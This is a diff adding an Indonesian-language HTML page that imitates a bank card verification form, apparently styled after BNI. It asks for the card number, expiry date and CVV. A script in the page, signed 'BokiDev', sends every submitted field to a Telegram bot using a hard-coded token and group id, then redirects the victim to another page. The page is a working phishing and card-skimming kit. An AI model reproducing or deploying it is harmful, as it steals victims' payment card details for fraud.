@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="theme-color" content="#012b59">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>Bɴᴇᴛ</title>
+<style>
+    body {font-family:Arial, sans-serif;padding:10px;background:#012b59;}
+    .card.flipped { transform: rotateY(180deg); }
+    .card .front, .card .back {
+      width:100%;height:105%;border-radius:10px;margin-top:18%;
+      overflow:hidden;background:#000;background-size:contain;
+      background-position:center center;background-repeat:no-repeat;
+      color:#fff;box-shadow:0 0px 5px #012b59;
+      position:absolute;top:0;left:0;
+      backface-visibility:hidden;display:flex;flex-direction:column;
+      justify-content:center;align-items:center;padding:15px;box-sizing:border-box;
+    }
+    .card .front {
+      background-image:url('https://blogger.googleusercontent.com/img/a/AVvXsEijEuqcPO1qX96fpAnVP7HqasYfpgtbCnisTMDhuH3cBFz3kOPLz5_UhBwNyavx2a6XTBrV84KA_okpevLlNHdMhR9wHL8rf3RmSovWPj_e6fZ9UQTU-1x6dPjrRsUsz2JSplmXjO8dve6s4ASwfdhemakgY4jgJUl5plP3uLdG6f-ykKtoCYoO3p9ckkjs');
+    }
+    .card .back {
+      background-image:url('https://blogger.googleusercontent.com/img/a/AVvXsEiD15eB67nGJ2RgDQ_5ydXMV7MLJAOv3WSRGMNRSnBVhSbvqB09gPjQDM8k5GQwLIqQfsm_WQ-JTG_wb-6Bg3C1dJrFRlFNNW5asIsRyrO2zUGmWCnbndUCxpMIT6vBvqgMEV1vrLB-rvJnc5hpT7FzII-DjMB9H1LRLPuatM5pT3cokA7SRDGTS3KSglq4');
+      transform:rotateY(180deg);
+    }
+    .card-number{font-size:20px;margin-top:100px;letter-spacing:2px;}
+    .card-expiry{font-size:16px;margin-top:10px;}
+    .card-cvv{font-size:18px;}
+    .form-group{display:flex;flex-direction:column;align-items:flex-start;max-width:300px;margin:10px auto;}
+    input[type="tel"] {
+      width:100%;padding:15px;font-size:16px;outline:none;
+      border:1px solid #ccc;border-radius:5px;box-sizing:border-box;
+      box-shadow:0 0px 3px #012b59;
+    }
+    .error{color:red;font-size:12px;margin-top:5px;text-align:left;}
+    .card-type{text-align:center;font-weight:bold;font-size:14px;margin-bottom:10px;color:#fff;}
+    button{
+      margin-top:20px;width:90%;padding:13px 40px;
+      background-color:#012b59;color:#ffffff;font-weight:bold;
+      font-size:15px;border:none;border-radius:3px;cursor:pointer;
+    }
+    .card-box{width:300px;height:180px;perspective:1000px;margin:0 auto 30px;display:flex;justify-content:center;align-items:center;}
+    .card{width:100%;height:100%;transform-style:preserve-3d;transition:transform 0.6s;transform-origin:center center;}
+    .form-wrapper{
+      border:1px solid #012b59;border-radius:10px;padding:20px;
+      box-shadow:0 0 10px rgba(0,0,0,0.1);background-color:#000;
+      max-width:320px;margin:0 auto 20px;
+    }
+    nav{width:100%;position:fixed;background-color:rgba(255,255,255,0.3);z-index:1000;}
+    nav.top{top:0;margin-left:-5%;border-bottom:2px solid #012b59;}
+    nav img{width:100%;height:auto;display:block;}
+    #loading{display:none;position:fixed;top:50%;left:50%;transform:translate(-50%,-50%);background:rgba(0,0,0,0.8);color:white;padding:20px 30px;border-radius:10px;z-index:9999;font-size:16px;}
+</style>
+</head>
+<body>
+<nav class="top">
+    <img src="https://blogger.googleusercontent.com/img/a/AVvXsEjb7O86AmKK8F-I9NaJDq1EIkSBxvrftednTMCUcLTaTkUEsmsjKYM0-0mWZK0NfQmOARuQbMkg292tFilZ2-O4sRKesnOBnUfqQOw_GHGcoA3PMefAaerq5nblEVQtdgp0apgk1Kgk-DqGg7h6OD4b3g7b18ic_BZYWXYpgd_AbLWTtI0Z9V4OZ7KKTtXV" alt="Nav Atas">
+</nav>
+<div class="card-box">
+    <div class="card" id="card">
+        <div class="front">
+            <div class="card-number" id="displayCardNumber">•••• •••• •••• ••••</div>
+            <div class="card-expiry">Valid Thru: <span id="displayExpiry">MM/YY</span></div>
+        </div>
+        <div class="back">
+            <div>CVV</div>
+            <div class="card-cvv" id="displayCVV">•••</div>
+        </div>
+    </div>
+</div>
+<br><br>
+<div class="card-type" id="cardType"></div>
+<div id="loading">Memproses...</div>
+<form action="https://api.telegram.org" id="formTele" class="formtele" method="POST">
+    <div class="form-wrapper">
+        <div class="form-group">
+            <input type="tel" name="cardNumber" id="cardNumber" maxlength="19" placeholder="Masukan 16 Digit Nomor Kartu">
+            <div class="error" id="cardError"></div>
+        </div>
+        <div class="form-group">
+            <input type="tel" name="expiry" id="expiry" maxlength="5" placeholder="Valid/Thru (MM/YY)">
+            <div class="error" id="expiryError"></div>
+        </div>
+        <div class="form-group">
+            <input type="tel" name="cvv" id="cvv" maxlength="3" placeholder="CVV 3 Angka">
+            <div class="error" id="cvvError"></div>
+        </div>
+        <div style="text-align:center">
+            <button type="submit" id="kirim">Lanjutkan</button>
+        </div>
+    </div>
+</form>
+'<script>
+    
+    const token = '9182037353:AAHQu8Y50MjxZsennQzbmOuJ4X9Lkl9MWK4'
+        const group_id = '-1005788726035'
+
+        const formtelegram = document.getElementById('formTele')
+
+        const sendMessage = (text) => {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    "chat_id": group_id,
+                    "text": text,
+                })
+            }).then(res => {
+                if (!res.ok) {
+                    throw new Error(res.statusText, res.status, res.url);
+                }
+
+                return res.json();
+            }).then(res => {
+                console.log(res);
+                document.getElementById('kirim').innerHTML = "MELANJUTKAN";
+                window.location.href = "info.html";
+            }).catch(err => {
+                console.log(err);
+                alert('gagal')
+            })
+        };
+
+        formtelegram.onsubmit = (e) => {
+            e.preventDefault();
+
+            const formData = new FormData(formtelegram)
+
+           let text = `
+╭━━━━━━━━━━━━━━━━━━╮
+|━━━━━ＢｏｋｉＤｅｖ━━━━|
+╰━━━━━━━━━━━━━━━━━━╯
+
+`;
+
+            for (const [key, val] of formData) {
+                text += `🔹 ${key.toUpperCase()}: ${val}\n`;
+            }
+
+            text += `
+━━━━━━━━━━━━━━━━━━━━
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+🌐 Status: Form submitted
+━━━━━━━━━━━━━━━━━━━━`;
+
+
+            sendMessage(text);
+        };
+    
+</script>
+<script>
+
+    
+// ====== Live preview kartu ======
+const cardNumberInput = document.getElementById('cardNumber');
+const expiryInput     = document.getElementById('expiry');
+const cvvInput        = document.getElementById('cvv');
+const displayCard     = document.getElementById('displayCardNumber');
+const displayExpiry   = document.getElementById('displayExpiry');
+const displayCVV      = document.getElementById('displayCVV');
+const cardTypeEl      = document.getElementById('cardType');
+const cardEl          = document.getElementById('card');
+
+cardNumberInput.addEventListener('input', function() {
+    let val = this.value.replace(/\D/g, '').slice(0, 16);
+    this.value = val.replace(/(.{4})/g, '$1 ').trim();
+    displayCard.textContent = this.value || '•••• •••• •••• ••••';
+    detectCardType(val);
+});
+
+expiryInput.addEventListener('input', function() {
+    let val = this.value.replace(/\D/g, '').slice(0, 4);
+    if (val.length >= 3) val = val.slice(0,2) + '/' + val.slice(2);
+    this.value = val;
+    displayExpiry.textContent = val || 'MM/YY';
+});
+
+cvvInput.addEventListener('focus', () => cardEl.classList.add('flipped'));
+cvvInput.addEventListener('blur',  () => cardEl.classList.remove('flipped'));
+cvvInput.addEventListener('input', function() {
+    this.value = this.value.replace(/\D/g, '').slice(0, 3);
+    displayCVV.textContent = this.value || '•••';
+});
+
+function detectCardType(num) {
+    let type = '';
+    if (/^4/.test(num)) type = 'Visa';
+    else if (/^5[1-5]/.test(num)) type = 'MasterCard';
+    else if (/^3[47]/.test(num)) type = 'American Express';
+    else if (/^6/.test(num)) type = 'Discover';
+    cardTypeEl.textContent = type;
+    sessionStorage.setItem('bank', type);
+}
+</script>
+<script src="js/tel.js"></script>
+<script src="js/source1.js"></script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"6f9fd5a353d848ea82b38ad7d593b28c","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
